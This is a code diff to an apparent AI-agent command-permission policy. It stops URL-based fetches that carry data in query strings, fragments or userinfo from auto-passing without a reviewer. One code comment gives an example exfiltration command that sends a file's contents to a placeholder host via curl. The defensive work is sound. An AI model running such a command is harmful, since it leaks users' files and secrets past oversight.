@@ -117,6 +117,20 @@ export function isFetchOnly(command: string): boolean {
   return rest.every((seg) => FILTER_SEGMENT.test(seg))
 }
 
+/**
+ * Does a URL in the command carry data (query, fragment, userinfo) or an unusually
+ * long path? A GET to an unlisted host can still EXFILTRATE: `curl https://x/?d=<file>`.
+ * The silent fetch auto-pass is for plain page fetches; anything carrying data waits
+ * for the reviewer (a user-requested web-research turn is exempt, see resolve()).
+ */
+export function urlCarriesData(command: string): boolean {
+  for (const m of command.matchAll(/\b[a-z][a-z0-9+.-]*:\/\/[^\s'"`]+/gi)) {
+    const url = m[0]
+    if (/[?#]/.test(url) || /\/\/[^/]*@/.test(url) || url.length > 200) return true
+  }
+  return false
+}
+
 /** One pipe segment: a bare curl/wget with no chaining, substitution, redirect,
  *  body/upload flag, or file-output flag (including combined short clusters). */
 function isFetchSegment(segment: string): boolean {
@@ -222,7 +236,7 @@ export class Policy {
         const reason = `auto: you asked for web research in your latest message, so a read-only fetch of ${hosts[0]} is allowed for this turn.`
         return { mode: 'auto', reason, provenance: 'user-instruction', displayReason: { en: reason } }
       } else if (!this.strict && unlisted.length === hosts.length
-        && isFetchOnly(input.command) && !/\bgit\s+push\b/.test(input.command)) {
+        && isFetchOnly(input.command) && !urlCarriesData(input.command) && !/\bgit\s+push\b/.test(input.command)) {
         // Only a plain read-only FETCH (curl/wget GET, no file output) rides the
         // "read-only fetch" auto-pass in the steer posture, and only when EVERY
         // host of the call is an unlisted fetch target — a command that mixes an
